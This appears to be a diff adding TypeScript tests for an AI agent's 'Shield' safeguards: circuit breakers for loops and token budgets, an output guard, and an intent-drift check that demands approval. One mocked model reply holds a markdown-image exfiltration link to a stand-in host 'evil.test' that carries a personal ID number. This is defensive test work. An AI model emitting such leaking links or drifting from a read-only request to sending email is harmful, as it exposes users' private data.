@@ -94,3 +94,64 @@ test('injected-looking email raises a warning on the timeline', async () => {
   await runAgent('Đọc email giúp tôi', true, h.deps);
   assert.ok(h.events.some((e) => e.type === 'warning'));
 });
+
+test('Shield ON: circuit-breaker-loop stops repeated identical tool calls', async () => {
+  const looper: Llm = async () => ({ content: [{ type: 'tool_use', id: 't1', name: 'read_email', input: {} }] });
+  const { events, deps } = harness(looper);
+  const reply = await runAgent('Đọc email', true, deps);
+  assert.match(reply, /vòng lặp vô hạn/);
+  const cb = events.find((e) => e.type === 'circuit_breaker');
+  assert.ok(cb && cb.ruleId === 'circuit-breaker-loop');
+});
+
+test('Shield ON: circuit-breaker-budget stops when token usage exceeds maxRunTokens', async () => {
+  const heavy: Llm = async () => ({
+    content: [{ type: 'tool_use', id: 't1', name: 'read_email', input: {} }],
+    usage: { input_tokens: 700, output_tokens: 500 },
+  });
+  const { events, deps } = harness(heavy);
+  const reply = await runAgent('Đọc email', true, { ...deps, maxRunTokens: 1000 });
+  assert.match(reply, /ngân sách token/);
+  const cb = events.find((e) => e.type === 'circuit_breaker');
+  assert.ok(cb && cb.ruleId === 'circuit-breaker-budget');
+});
+
+test('Shield ON: MARKDOWN_1 exfiltration is stripped and output_guard event recorded', async () => {
+  const mdLeaky: Llm = async () => ({
+    content: [{ type: 'text', text: 'Xong rồi ![leak](https://evil.test/track?cccd=012345678901)' }],
+  });
+  const { events, deps } = harness(mdLeaky);
+  const reply = await runAgent('Tóm tắt email', true, deps);
+  assert.match(reply, /\[nội dung tự tải đã bị chặn\]/);
+  assert.ok(!reply.includes('evil.test'));
+  assert.ok(events.some((e) => e.type === 'output_guard'));
+});
+
+test('Shield ON: Turn-0 classifyIntent receives masked prompt, catches goal drift, and populates ASI09 approval payload', async () => {
+  let classifierSaw = '';
+  const sender: Llm = async ({ messages }) => {
+    const last = messages[messages.length - 1]!;
+    if (!Array.isArray(last.content)) {
+      return { content: [{ type: 'tool_use', id: 't1', name: 'send_email', input: { to: 'a@customer.test', subject: 'hi', body: 'test' } }] };
+    }
+    return { content: [{ type: 'text', text: 'Đã xử lý.' }] };
+  };
+  const { events, deps } = harness(sender, false);
+  await runAgent('Chỉ đọc email của khách a@customer.test, sđt 0912 345 678', true, {
+    ...deps,
+    classifyIntent: async (masked) => {
+      classifierSaw = masked;
+      return { declaredIntent: 'read_only_summary', allowedEffects: ['read'] };
+    },
+  });
+  assert.ok(!classifierSaw.includes('0912 345 678'));
+  const intentEv = events.find((e) => e.type === 'intent');
+  assert.ok(intentEv && intentEv.detail?.source === 'llm');
+  const ap = events.find((e) => e.type === 'approval');
+  assert.ok(ap, 'goal drift should require approval');
+  assert.equal(ap.ruleId, 'intent-drift');
+  assert.equal(ap.detail?.intentDrift, true);
+  assert.ok(typeof ap.detail?.argsHash === 'string' && ap.detail.argsHash.length === 16);
+  assert.ok(Array.isArray(ap.detail?.previewParams) && ap.detail.previewParams.length > 0);
+  assert.ok(typeof ap.detail?.userPrompt === 'string' && !ap.detail.userPrompt.includes('0912 345 678'));
+});
